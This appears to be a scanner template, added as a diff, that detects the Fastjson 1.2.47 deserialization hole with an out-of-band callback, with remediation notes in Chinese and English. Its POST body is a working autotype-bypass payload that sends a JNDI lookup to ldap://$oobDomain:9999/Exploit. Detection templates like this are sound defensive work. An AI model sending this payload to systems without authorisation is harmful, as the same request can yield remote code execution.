@@ -1,0 +1,84 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2956
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /fastjson-1.2.47/
+    Headers: 'Content-Type: application/json'
+    PostData: |-
+      {
+      "a": {
+      "@type": "java.lang.Class",
+      "val": "com.sun.rowset.JdbcRowSetImpl"
+      },
+      "b": {
+      "@type": "com.sun.rowset.JdbcRowSetImpl",
+      "dataSourceName": "ldap://$oobDomain:9999/Exploit",
+      "autoCommit": true
+      }
+      }
+    AdditionalParams: ""
+    Remark: 探测请求：反序列化/JNDI 指向反连地址（$oobDomain 由引擎注入）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    OobWaitMs: 8000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-502
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - fastjson
+Tags:
+  - rce
+  - deserialization
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Fastjson1-2-47 反序列化漏洞复现
+    Description: |-
+      Fastjson 是阿里巴巴公司开源的一款 json 解析器，其性能优越，被广泛应用于各大厂商的 Java 项目中。Fastjson 提供了 autotype 功能，允许用户在反序列化数据中通过 “@type” 指定反序列化的类型，其次，Fastjson 自定义的反序列化机制时会调用指定类中的 setter 方法及部分 getter 方法，那么当组件开启了 autotype 功能并且反序列化不可信数据时，攻击者可以构造数据，使目标应用的代码执行流程进入特定类的特定 setter 或者 getter 方法中，若指定类的指定方法中有可被恶意利用的逻辑（也就是通常所指的“Gadget”），则会造成一些严重的安全问题。并且在 Fastjson 1.2.47 及以下版本中，利用其缓存机制可实现对未开启 autotype 功能的绕过。
+      反序列化/JNDI 地址指向反连域名（$oobDomain 由引擎注入），反连平台按 token 命中即判定。
+      目标无法出网、JDK 受限或反连平台未配置时漏报（安全侧失败）。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: Fastjson1-2-47 反序列化漏洞复现
+  en:
+    Name: Fastjson1-2-47 Deserialization (OOB)
+    Description: |-
+      Deserialization/JNDI points at the OOB domain ($oobDomain injected by the engine); a token callback confirms it.
+      Misses without egress, on restricted JDKs, or when the OOB platform is not configured.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Fastjson1-2-47
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
